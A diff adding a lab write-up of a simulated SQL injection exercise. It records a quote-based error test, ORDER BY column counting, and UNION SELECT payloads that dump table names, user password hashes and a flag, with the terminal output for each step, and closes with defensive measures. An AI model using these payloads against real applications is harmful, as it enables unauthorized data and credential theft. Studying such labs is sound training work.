@@ -1,0 +1,321 @@
+# Lab 03 — SQL Injection: From Error to Data
+
+**Platform:** TechBiz Security Academy  
+**Category:** Web Application Security  
+**Lab Environment:** TechBiz Security Practice Range  
+**Target:** `http://10.10.10.5/product.php?id=1`  
+**Database:** MySQL 5.7.33  
+**Score:** 10/10  
+**Status:** Successfully Completed
+
+---
+
+## 1. Lab Overview
+
+This lab focused on identifying and exploiting a simulated SQL Injection vulnerability in a web application's product parameter.
+
+The exercise demonstrated how an application can become vulnerable when user-controlled input is directly concatenated into an SQL query without proper validation or parameterization.
+
+The investigation followed a structured SQL Injection workflow:
+
+1. Confirm the injectable parameter using an SQL syntax error.
+2. Determine the number of columns returned by the original query.
+3. Enumerate database table names using `information_schema`.
+4. Extract records from the credentials table using `UNION SELECT`.
+5. Retrieve a flag from the notes table to complete the lab.
+
+All activities were performed within the authorized, simulated TechBiz Security Academy practice range.
+
+## 2. Lab Environment
+
+| Component | Details |
+|---|---|
+| Practice environment | TechBiz Security Academy |
+| Target application | Product page |
+| Target URL | `http://10.10.10.5/product.php?id=1` |
+| Vulnerable parameter | `id` |
+| Database engine | MySQL |
+| Database version | 5.7.33 |
+| SQL injection technique | Error-based confirmation and UNION-based extraction |
+| Lab score | 10/10 |
+
+## 3. Objective 1 — Confirm SQL Injection
+
+The first objective was to determine whether the `id` parameter was vulnerable to SQL Injection.
+
+### Test payload
+
+```sql
+1'
+```
+
+### Command
+
+```bash
+sqli 1'
+```
+
+### Actual terminal response
+
+```text
+ERROR 1064 (42000): You have an error in your SQL syntax;
+check the manual that corresponds to your MySQL 5.7.33
+server version for the right syntax to use near ''''
+at line 1
+```
+
+### Analysis
+
+The single quotation mark caused a database syntax error.
+
+This indicated that the supplied input was being incorporated into the SQL query without appropriate handling.
+
+The lab confirmed the injection vulnerability.
+
+**Objective result:** Completed successfully.
+
+**Knowledge gained:** Database error messages can reveal information about how an application processes user-controlled input.
+
+## 4. Objective 2 — Determine the Number of Columns
+
+The next objective was to identify how many columns the original SQL query returned.
+
+The `ORDER BY` technique was used to test column positions.
+
+### Test 1
+
+```bash
+sqli 1 ORDER BY 3-- -
+```
+
+Result:
+
+```text
+Product found. (query returned normally)
+```
+
+### Test 2
+
+```bash
+sqli 1 ORDER BY 4-- -
+```
+
+Result:
+
+```text
+ERROR 1054 (42S22): Unknown column '4' in 'order clause'
+```
+
+### Analysis
+
+The third column position was accepted, while the fourth caused an error.
+
+This established that the original query returned three columns.
+
+**Confirmed column count: 3**
+
+**Objective result:** Completed successfully.
+
+## 5. Objective 3 — Enumerate Database Tables
+
+The next step was to identify the tables available in the database.
+
+The MySQL `information_schema.tables` metadata table was queried using `UNION SELECT`.
+
+### Payload
+
+```sql
+0 UNION SELECT 1,table_name,3 FROM information_schema.tables-- -
+```
+
+### Command
+
+```bash
+sqli 0 UNION SELECT 1,table_name,3 FROM information_schema.tables-- -
+```
+
+### Actual terminal response
+
+```text
+| 1 | users    | 3 |
+| 1 | products | 3 |
+| 1 | notes    | 3 |
+```
+
+### Analysis
+
+The query returned three database table names:
+
+| Table | Purpose identified in the lab |
+|---|---|
+| users | Stores user credentials |
+| products | Stores product information |
+| notes | Contains stored notes and the lab flag |
+
+The `users` table was identified as the table containing credentials.
+
+**Objective result:** Completed successfully.
+
+## 6. Objective 4 — Extract Credential Records
+
+After identifying the `users` table, the next objective was to retrieve its username and password fields.
+
+### Payload
+
+```sql
+0 UNION SELECT 1,username,password FROM users-- -
+```
+
+### Command
+
+```bash
+sqli 0 UNION SELECT 1,username,password FROM users-- -
+```
+
+### Actual terminal response
+
+```text
+| 1 | admin   | 5f4dcc3b5aa765d61d8327deb882cf99 |
+| 1 | jsmith  | e10adc3949ba59abbe56e057f20f883e |
+| 1 | finance | 25d55ad283aa400af464c76d713c07ad |
+```
+
+### Extracted records
+
+| Username | Password hash |
+|---|---|
+| admin | `5f4dcc3b5aa765d61d8327deb882cf99` |
+| jsmith | `e10adc3949ba59abbe56e057f20f883e` |
+| finance | `25d55ad283aa400af464c76d713c07ad` |
+
+### Security analysis
+
+The exercise demonstrated that an SQL Injection vulnerability can expose sensitive database records, including usernames and password hashes.
+
+Password hashes are not plaintext passwords. The examples also demonstrate why applications should use modern, password-specific hashing algorithms such as Argon2id or bcrypt rather than fast general-purpose hashes.
+
+**Objective result:** Completed successfully.
+
+## 7. Objective 5 — Retrieve the Lab Flag
+
+The final objective was to retrieve the flag stored in the `notes` table.
+
+### Payload
+
+```sql
+0 UNION SELECT 1,title,content FROM notes-- -
+```
+
+### Command
+
+```bash
+sqli 0 UNION SELECT 1,title,content FROM notes-- -
+```
+
+### Actual terminal response
+
+```text
+| 1 | 1 | TBS{union_select_dumps_the_db} |
+```
+
+### Retrieved flag
+
+```text
+TBS{union_select_dumps_the_db}
+```
+
+The flag was submitted successfully to the lab panel.
+
+**Objective result:** Completed successfully.
+
+## 8. SQL Injection Techniques Learned
+
+| Technique | Purpose |
+|---|---|
+| Single quotation mark (`'`) | Test whether input affects SQL syntax |
+| `ORDER BY` | Determine the number of query columns |
+| `information_schema.tables` | Enumerate database tables |
+| `UNION SELECT` | Combine query results to retrieve database information |
+| SQL comments (`-- -`) | Terminate the remaining portion of the original query in this lab |
+
+## 9. Security Lessons and Defensive Measures
+
+This exercise demonstrated several important web application security risks.
+
+### Risks identified
+
+- Direct concatenation of user input into SQL statements.
+- Exposure of database error messages.
+- Unauthorized access to database metadata.
+- Exposure of usernames and password hashes.
+- Potential extraction of sensitive application records.
+
+### Recommended defensive measures
+
+1. **Use prepared statements:** Parameterized SQL queries prevent user input from being interpreted as SQL syntax.
+2. **Validate input:** Enforce expected input types and ranges for parameters such as product IDs.
+3. **Suppress detailed database errors:** Avoid exposing internal SQL errors to application users.
+4. **Apply least privilege:** Give application database accounts only the permissions they require.
+5. **Protect credentials:** Store passwords using Argon2id or bcrypt with appropriate configuration.
+6. **Monitor suspicious activity:** Log and investigate unexpected database errors and unusual query patterns.
+
+## 10. Practical Learning Outcomes
+
+By completing this exercise, I demonstrated practical understanding of:
+
+- Recognizing SQL Injection vulnerabilities.
+- Using database error responses during vulnerability identification.
+- Determining SQL query column counts.
+- Understanding MySQL database metadata.
+- Enumerating database tables.
+- Applying UNION-based SQL Injection in an authorized practice environment.
+- Understanding the risks of exposed credential records.
+- Identifying defensive controls for SQL Injection prevention.
+
+## 11. Completion Evidence
+
+The lab terminal confirmed the following:
+
+```text
+[+] Objective complete — Trigger a database error to confirm injection
+
+[+] Objective complete — Determine the number of columns
+
+[+] Objective complete — Enumerate table names
+
+[+] Objective complete — Get output back with a UNION SELECT
+
+[+] Objective complete — Dump credentials from the users table
+
+████ LAB COMPLETE ████
+
+All objectives met and all questions answered.
+
+Next lab unlocked: Cross-Site Scripting: Filters and Bypasses
+```
+
+### Final Results
+
+| Assessment | Result |
+|---|---|
+| SQL Injection confirmation | Passed |
+| Column enumeration | Passed |
+| Table enumeration | Passed |
+| UNION SELECT extraction | Passed |
+| Credential extraction | Passed |
+| Flag retrieval | Passed |
+| Final score | 10/10 |
+
+## 12. Conclusion
+
+The SQL Injection: From Error to Data lab was successfully completed with a score of 10/10.
+
+The exercise demonstrated how an inadequately protected SQL query can expose database structure, user credentials and application records through carefully constructed SQL Injection payloads.
+
+The practical investigation progressed from confirming an injectable parameter to determining the query structure, enumerating database tables and retrieving information through UNION-based SQL Injection.
+
+The experience reinforced the importance of secure coding practices, parameterized queries, database access controls and proper handling of sensitive information.
+
+**Final Status: SUCCESSFULLY COMPLETED — 10/10**
+
+**Next Learning Path:** Cross-Site Scripting: Filters and Bypasses
